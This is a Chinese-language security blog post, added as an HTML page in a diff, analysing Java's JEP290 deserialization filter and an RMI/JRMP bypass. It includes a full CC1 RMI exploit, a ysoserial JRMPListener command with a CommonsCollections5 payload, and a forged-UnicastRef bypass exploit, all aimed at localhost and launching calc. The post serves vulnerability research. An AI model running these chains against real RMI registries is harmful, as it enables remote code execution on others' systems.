@@ -1,0 +1,328 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>JEP290 · 月笔记</title>
+<meta name="description" content="JRMOJEP290 是 Java 底层为了缓解反序列化攻击提出的一种解决方案，主要做了以下几件事 1、提供一个限制反序列化类的机制，白名单或者黑名单。 2、限制反序列化的深度和复杂度。 3、为 RMI 远程调用对象提供了一个验证类的机制。 4、定义一个可配置的过滤机制，比如可以通过配置 properties 文件的形式来定义过滤器。 官…">
+<meta property="og:title" content="JEP290 · 月笔记">
+<meta property="og:description" content="JRMOJEP290 是 Java 底层为了缓解反序列化攻击提出的一种解决方案，主要做了以下几件事 1、提供一个限制反序列化类的机制，白名单或者黑名单。 2、限制反序列化的深度和复杂度。 3、为 RMI 远程调用对象提供了一个验证类的机制。 4、定义一个可配置的过滤机制，比如可以通过配置 properties 文件的形式来定义过滤器。 官…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/ntyalguvcdgdg8bt.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/ntyalguvcdgdg8bt.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=漏洞研究">漏洞研究</a>
+      <span>/</span><span class="crumb-current">漏洞研究 / JEP</span>
+    </nav>
+    <h1>JEP290</h1>
+    <div class="article-meta">
+      <span>2026-04-08</span><span class="dot">·</span>
+      <span>1.3 万字</span><span class="dot">·</span>
+      <span>约 29 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/ntyalguvcdgdg8bt" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<font style="color:rgb(80, 80, 92);">JRMOJEP290 是 Java 底层为了缓解反序列化攻击提出的一种解决方案，主要做了以下几件事</font>
+<font style="color:rgb(80, 80, 92);">1、提供一个限制反序列化类的机制，白名单或者黑名单。  
+</font><font style="color:rgb(80, 80, 92);">2、限制反序列化的深度和复杂度。  
+</font><font style="color:rgb(80, 80, 92);">3、为 RMI 远程调用对象提供了一个验证类的机制。  
+</font><font style="color:rgb(80, 80, 92);">4、定义一个可配置的过滤机制，比如可以通过配置 properties 文件的形式来定义过滤器。</font>
+<font style="color:rgb(80, 80, 92);">官方从 8u121，7u13，6u141 分别支持了这个 JEP</font>
+<h1 id="jep290防御手段分析">JEP290防御手段分析<a class="anchor" href="#jep290防御手段分析" aria-hidden="true">#</a></h1>
+<p>搭建一个RMI服务端，尝试用cc1去攻击</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.RMI.Client;
+
+import org.apache.commons.collections.Transformer;
+import org.apache.commons.collections.functors.ConstantTransformer;
+import org.apache.commons.collections.functors.InvokerTransformer;
+import org.apache.commons.collections.functors.ChainedTransformer;
+import org.apache.commons.collections.map.TransformedMap;
+
+import java.lang.annotation.Target;
+import java.lang.reflect.Constructor;
+import java.lang.reflect.InvocationHandler;
+import java.lang.reflect.Proxy;
+import java.rmi.Remote;
+import java.rmi.registry.LocateRegistry;
+import java.rmi.registry.Registry;
+import java.util.HashMap;
+import java.util.Map;
+
+public class RmiAttack {
+    public static void main(String[] args) throws Exception{
+        Transformer[] transformers = new Transformer[] {
+                new ConstantTransformer(Runtime.class),
+                new InvokerTransformer(
+                        &quot;getMethod&quot;,
+                        new Class[]{String.class, Class[].class},
+                        new Object[]{&quot;getRuntime&quot;, null}
+                ),
+                new InvokerTransformer(
+                        &quot;invoke&quot;,
+                        new Class[]{Object.class, Object[].class},
+                        new Object[]{null, null}
+                ),
+                new InvokerTransformer(
+                        &quot;exec&quot;,
+                        new Class[]{String.class},
+                        new Object[]{&quot;calc&quot;}
+                )
+        };
+        ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+        HashMap&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+        hashMap.put(&quot;value&quot;, &quot;value&quot;);
+        Map map = TransformedMap.decorate(hashMap, null, chainedTransformer);
+        Class&lt;?&gt; clazz = Class.forName(&quot;sun.reflect.annotation.AnnotationInvocationHandler&quot;);
+        Constructor&lt;?&gt; aih = clazz.getDeclaredConstructor(Class.class, Map.class);
+        aih.setAccessible(true);
+        Object o = aih.newInstance(Target.class, map);
+        Registry registry = LocateRegistry.getRegistry(&quot;127.0.0.1&quot;, 1099);
+        InvocationHandler handler = (InvocationHandler) o;
+        Remote remote = Remote.class.cast(Proxy.newProxyInstance(
+                Remote.class.getClassLoader(),
+                new Class[]{Remote.class},
+                handler
+        ));
+        registry.bind(&quot;remoteObj&quot;, remote);
+    }
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775565939183-91f6350a-3c14-4e57-aa6d-d3ec30863cd9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>报错被JEP290拦截了</p>
+<p>我们查看官方文档对JEP290的描述，去查找增加的Filter点是什么</p>
+<p><a href="https://openjdk.org/jeps/290" target="_blank" rel="noopener noreferrer">JEP 290: Filter Incoming Serialization Data</a></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775566090254-e0816c6b-3d86-408c-8452-c7504012133e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>我们调试分析一下，看一下这个ObjectInpputStream是怎么触发的</p>
+<p>将断点下载ObjectInputStram的filterCheck方法</p>
+<p>调试服务端，运行客户端开始调试</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567066192-d0ae0a73-0e53-451e-9d33-a0563e736e15.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>从这里开始分析</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567350270-7ae90543-e268-40fc-8240-d444927826be.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>此处触发了反序列化</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567405502-a27dd889-933f-43a9-aab3-bca6e30ca399.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>继续跟进调用栈</p>
+<p>ObjectInputStream类调用了readObject0方法，继续跟进</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567500080-37b0fd19-5574-4927-a4de-6d834cc49a85.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>调用了checkResolve方法，继续跟进</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567633679-c31080cf-0f46-4182-8f2e-be445ba7596f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>跟进readClassDesc方法，这个方法主要是读取并返回类描述符，并判断这一类描述符是否可以解析为本地VM中的类</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567741582-b93d6478-aab2-43da-b62e-41d8cc8fe404.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>继续跟进，直到filterCheck方法中</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567808033-cac89886-f01d-4be6-8051-65e235dcebdc.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>filterChekc方法中调用了checkInput方法来判断输入是否合法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567865980-64324382-0680-427b-8e76-60e829e3663c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer">&lt;font style="color:rgb(80, 80, 92);"&gt;这里的判断会进行两次，一个是开启 JVM 的 &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(83, 83, 96);&quot;&gt;java.rmi.Remote&lt;/font&gt;</code>&lt;font style="color:rgb(80, 80, 92);"&gt; 类，另一个是我们放入的恶意利用类 &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(83, 83, 96);&quot;&gt;sun.reflect.annotation.AnnotationInvocationHandler&lt;/font&gt;</code>&lt;font style="color:rgb(80, 80, 92);"&gt;，第一次会先判断 &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(83, 83, 96);&quot;&gt;java.rmi.Remote&lt;/font&gt;</code>&lt;font style="color:rgb(80, 80, 92);"&gt; 类是否合法&lt;/font&gt;<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775567955347-cac7c211-2bd3-444f-8b62-964f2ed29b13.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里的判断也就是白名单了，会判断是否满足下面几个条件中的任意一个</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">return String.class != var2 &amp;&amp; !Number.class.isAssignableFrom(var2) &amp;&amp; !Remote.class.isAssignableFrom(var2) &amp;&amp; !Proxy.class.isAssignableFrom(var2) &amp;&amp; !UnicastRef.class.isAssignableFrom(var2) &amp;&amp; !RMIClientSocketFactory.class.isAssignableFrom(var2) &amp;&amp; !RMIServerSocketFactory.class.isAssignableFrom(var2) &amp;&amp; !ActivationID.class.isAssignableFrom(var2) &amp;&amp; !UID.class.isAssignableFrom(var2) ? Status.REJECTED : Status.ALLOWED;</code></pre></figure>
+<font style="color:rgb(80, 80, 92);">而这里，我们的 </font>`<font style="color:rgb(83, 83, 96);">sun.reflect.annotation.AnnotationInvocationHandler</font>`<font style="color:rgb(80, 80, 92);"> 类并不在这些白名单中，所以会被过滤</font>
+<p>第二次判断：<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775568265630-7c9237e3-6c49-47f9-9190-7dc9a2109ff2.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775568479116-addb986b-0f76-4825-9a0d-8dd42f935d7a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h1 id="jep290绕过">JEP290绕过<a class="anchor" href="#jep290绕过" aria-hidden="true">#</a></h1>
+<p>这里我们先看一下白名单里面都有什么</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">String.class
+Number.class
+Remote.class
+Proxy.class
+UnicastRef.class
+RMIClientSocketFactory.class
+RMIServerSocketFactory.class
+ActivationID.class
+UID.class</code></pre></figure>
+<h2 id="rmi绕过">RMI绕过<a class="anchor" href="#rmi绕过" aria-hidden="true">#</a></h2>
+<p>在RMI中的JRMP这一步是可以绕过JEP290的，我们先来看一下原理图<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775607004557-91fd9c95-1ec5-4861-a85c-1a273c71f439.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>先用yso起一个JRMP，监听4444端口</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">java -cp ysoserial-all.jar ysoserial.exploit.JRMPListener 4444 CommonsCollections5 calc</code></pre></figure>
+<p>然后编写bypass exp</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">package moon5.fun.RMI.Client;
+
+import sun.rmi.server.UnicastRef;
+import sun.rmi.transport.LiveRef;
+import sun.rmi.transport.tcp.TCPEndpoint;
+
+import java.lang.reflect.Proxy;
+import java.rmi.registry.LocateRegistry;
+import java.rmi.registry.Registry;
+import java.rmi.server.ObjID;
+import java.rmi.server.RemoteObjectInvocationHandler;
+import java.util.Random;
+
+public class RmiBypassEP290 {
+    public static void main(String[] args) throws Exception{
+        Registry registry = LocateRegistry.getRegistry(&quot;127.0.0.1&quot;, 1099);
+        ObjID id = new ObjID(new Random().nextInt());
+        TCPEndpoint te = new TCPEndpoint(&quot;127.0.0.1&quot;, 4444);
+        UnicastRef ref = new UnicastRef(new LiveRef(id, te, false));
+        RemoteObjectInvocationHandler handler = new RemoteObjectInvocationHandler(ref);
+        Registry proxy = (Registry) Proxy.newProxyInstance(
+                RmiBypassEP290.class.getClassLoader(),
+                new Class[]{Registry.class},
+                handler
+
+        );
+        registry.bind(&quot;test&quot;, proxy);
+    }
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775608410846-38edecf3-7035-4975-bcda-78e58538e25f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775608417053-3387fd84-f36f-4639-86a6-65d588fd8f81.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:rgb(80, 80, 92);">这个 payload 的原理就是伪造了一个 </font>`<font style="color:rgb(83, 83, 96);">UnicastRef</font>`<font style="color:rgb(80, 80, 92);"> 用于跟注册中心通信，我们从 </font>`<font style="color:rgb(83, 83, 96);">bind()</font>`<font style="color:rgb(80, 80, 92);"> 方法开始分析一下这一整个流程。</font>
+<h3 id="ltfont-stylecolorrgb80-80-92gt绕过分析ltfontgt">&lt;font style="color:rgb(80, 80, 92);"&gt;绕过分析&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb80-80-92gt绕过分析ltfontgt" aria-hidden="true">#</a></h3>
+<p>我们获取的这个注册中心其实就是封装了LiveRef和UnicastRef的Registry的stub存根对象，这个我们在学习RMI的时候已经给大家分析过了</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775608683201-18230428-715f-4e57-8a91-d98c05e96a11.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>当我们调用bind方法时，底层会通过UnicastRef对象与注册中心进行通信，&lt;font style="color:rgb(80, 80, 92);"&gt;并将绑定的对象名称以及要绑定的远程对象发过去，注册中心在后续会对应进行反序列化&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775608932820-618adad5-57f8-4fca-9ae0-ee81b71eff18.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>我们来看一下yso中的JRMP做了哪些工作</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">ObjID id = new ObjID(new Random().nextInt()); // RMI registry
+TCPEndpoint te = new TCPEndpoint(host, port);
+UnicastRef ref = new UnicastRef(new LiveRef(id, te, false));
+RemoteObjectInvocationHandler obj = new RemoteObjectInvocationHandler(ref);
+Registry proxy = (Registry) Proxy.newProxyInstance(JRMPClient.class.getClassLoader(), new Class[] {
+    Registry.class
+}, obj);
+return proxy;</code></pre></figure>
+<font style="color:rgb(80, 80, 92);">这里返回了一个代理对象，上面用的这些类都在白名单里，当注册中心反序列化时，会调用到</font>`<font style="color:rgb(83, 83, 96);">RemoteObjectInvacationHandler</font>`<font style="color:rgb(80, 80, 92);">父类</font>`<font style="color:rgb(83, 83, 96);">RemoteObject</font>`<font style="color:rgb(80, 80, 92);">的</font>`<font style="color:rgb(83, 83, 96);">readObject</font>`<font style="color:rgb(80, 80, 92);">方法（因为</font>`<font style="color:rgb(83, 83, 96);">RemoteObjectInvacationHandler</font>`<font style="color:rgb(80, 80, 92);">没有</font>`<font style="color:rgb(83, 83, 96);">readObject</font>`<font style="color:rgb(80, 80, 92);">方法），在</font>`<font style="color:rgb(83, 83, 96);">readObject</font>`<font style="color:rgb(80, 80, 92);">里的最后一行会调用</font>`<font style="color:rgb(83, 83, 96);">ref.readExternal</font>`<font style="color:rgb(80, 80, 92);">方法，并将</font>`<font style="color:rgb(83, 83, 96);">ObjectInputStream</font>`<font style="color:rgb(80, 80, 92);">传进去：</font>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">readObject:424, RemoteObject (java.rmi.server)
+invoke0:-1, NativeMethodAccessorImpl (sun.reflect)
+invoke:62, NativeMethodAccessorImpl (sun.reflect)
+invoke:43, DelegatingMethodAccessorImpl (sun.reflect)
+invoke:498, Method (java.lang.reflect)
+invokeReadObject:1058, ObjectStreamClass (java.io)
+readSerialData:2122, ObjectInputStream (java.io)
+readOrdinaryObject:2013, ObjectInputStream (java.io)
+readObject0:1535, ObjectInputStream (java.io)
+defaultReadFields:2231, ObjectInputStream (java.io)
+readSerialData:2155, ObjectInputStream (java.io)
+readOrdinaryObject:2013, ObjectInputStream (java.io)
+readObject0:1535, ObjectInputStream (java.io)
+readObject:422, ObjectInputStream (java.io)
+dispatch:-1, RegistryImpl_Skel (sun.rmi.registry)
+oldDispatch:450, UnicastServerRef (sun.rmi.server)
+dispatch:294, UnicastServerRef (sun.rmi.server)
+run:200, Transport$1 (sun.rmi.transport)
+run:197, Transport$1 (sun.rmi.transport)
+doPrivileged:-1, AccessController (java.security)
+serviceCall:196, Transport (sun.rmi.transport)
+handleMessages:568, TCPTransport (sun.rmi.transport.tcp)
+run0:826, TCPTransport$ConnectionHandler (sun.rmi.transport.tcp)
+lambda$run$0:683, TCPTransport$ConnectionHandler (sun.rmi.transport.tcp)
+run:-1, 1929194381 (sun.rmi.transport.tcp.TCPTransport$ConnectionHandler$$Lambda$5)
+doPrivileged:-1, AccessController (java.security)
+run:682, TCPTransport$ConnectionHandler (sun.rmi.transport.tcp)
+runWorker:1142, ThreadPoolExecutor (java.util.concurrent)
+run:617, ThreadPoolExecutor$Worker (java.util.concurrent)
+run:745, Thread (java.lang)</code></pre></figure>
+<p>继续跟进</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775609701992-46018821-88d0-4370-b78f-2a0570f3b478.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里调用了LiveRef的read方法，继续跟进</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775609731885-56ee65ac-a73b-4ef0-9751-357652e60cfd.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775609751932-87ff5876-fa81-4992-a15c-0cb8a753aa68.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里我们可以看到，此处将我们exp中传入的LiveRef赋值给了var5变量，里面包含了JRMP的ip和端口用于后续注册中心和JRMP建立通信</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775609902032-ecbc56c8-899f-4ccd-adb6-f59dccf1a717.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775609988430-141aecaa-5ee4-482c-b9b1-f387ba4552c2.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>跟进saveRef方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775610013016-0b7b3a1d-9178-428a-9622-d94c4e12af12.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775610035807-78566681-531c-4b2b-96e2-8ab17417c902.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里会将TCPEndpoint和LiveRef建立一个映射关系</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775610218246-a630af05-a146-4522-bb5d-f4cc76d95ccf.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>到此处，和JRMP的通信基本上就结束了之后我们回到stub中的dispatch中，这里在调用了readObject后又继续调用了&lt;font style="color:#080808;background-color:#ffffff;"&gt;var2.releaseInputStream，跟进&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775610682986-b46c742c-7833-48ab-acf5-6ec10c1b2016.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>跟进resigterRefs方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775610716268-0e69bcda-06ea-4472-8945-e44bec910184.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里会获取一个Ref这个Ref也就是我们创建的JRMP连接</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775610782049-d0fce7d7-9cce-41c9-8267-a5c21e4b8ead.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>继续跟进&lt;font style="color:#080808;background-color:#ffffff;"&gt;registerRefs方法&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775610830635-ce3fbcf2-921d-40ba-bdb5-639781bacc37.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>继续跟进，知道进入DGCClient.makeDirtyCall()方法</p>
+<p>这里会将保存了Endpoint的HashSet转换成ObjId对象</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775610976217-96995193-fab4-4106-9c47-b8d82eb6467f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>跟进&lt;font style="color:#080808;background-color:#ffffff;"&gt;this.dgc.dirty&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775611110248-f7532b62-3ee5-4c71-b31f-0e9c74f998dd.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer">&lt;font style="color:rgb(80, 80, 92);"&gt;在&lt;/font&gt;&lt;font style="color:rgb(80, 80, 92);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(83, 83, 96);&quot;&gt;dirty()&lt;/font&gt;</code>&lt;font style="color:rgb(80, 80, 92);"&gt; &lt;/font&gt;&lt;font style="color:rgb(80, 80, 92);"&gt;方法中调用&lt;/font&gt;&lt;font style="color:rgb(80, 80, 92);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(83, 83, 96);&quot;&gt;wirteObject()&lt;/font&gt;</code>&lt;font style="color:rgb(80, 80, 92);"&gt; &lt;/font&gt;&lt;font style="color:rgb(80, 80, 92);"&gt;方法后，会用&lt;/font&gt;&lt;font style="color:rgb(80, 80, 92);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(83, 83, 96);&quot;&gt;invoke()&lt;/font&gt;</code>&lt;font style="color:rgb(80, 80, 92);"&gt; &lt;/font&gt;&lt;font style="color:rgb(80, 80, 92);"&gt;将数据发出去。&lt;/font&gt;</p>
+<p><code>&lt;font style=&quot;color:rgb(83, 83, 96);&quot;&gt;invoke()&lt;/font&gt;</code>&lt;font style="color:rgb(80, 80, 92);"&gt; 方法实现的过程就是从 socket 连接中先读取了输入，然后直接反序列化，此时的反序列化并没有设置 filter（白名单），所以这里可以直接导致注册中心 rce，所以我们可以伪造一个 socket 连接并把我们恶意序列化的对象发过去，这也就是当时用 ysoserial 开启的 JRMP&lt;/font&gt;<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775611167274-bf63f8f7-e41c-415b-ba92-6177e761c18c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775611210740-3c3e68e3-9bef-468b-aea6-1aa742fd9f5d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1775611220019-bc3d9883-9830-4d10-8f3c-8d2577666899.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>至此我们的分析结束了，思路还是很清晰的，总结一下就是在RMI的通信过程中依旧存在JEP290没有顾及到的反序列化之处</p>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="gcgha0yhre5k82sl.html"><span>← 更新一篇</span><b>FastJson c3p0利用</b></a><a class="pager-item next" href="fzw4bnfw8mllhe9n.html"><span>更早一篇 →</span><b>JNDI注入</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#rmi绕过">RMI绕过</a></li><li class="toc-l3"><a href="#ltfont-stylecolorrgb80-80-92gt绕过分析ltfontgt">&amp;lt;font style=&quot;color:rgb(80, 80, 92);&quot;&amp;gt;绕过分析&amp;lt;/font&amp;gt;</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
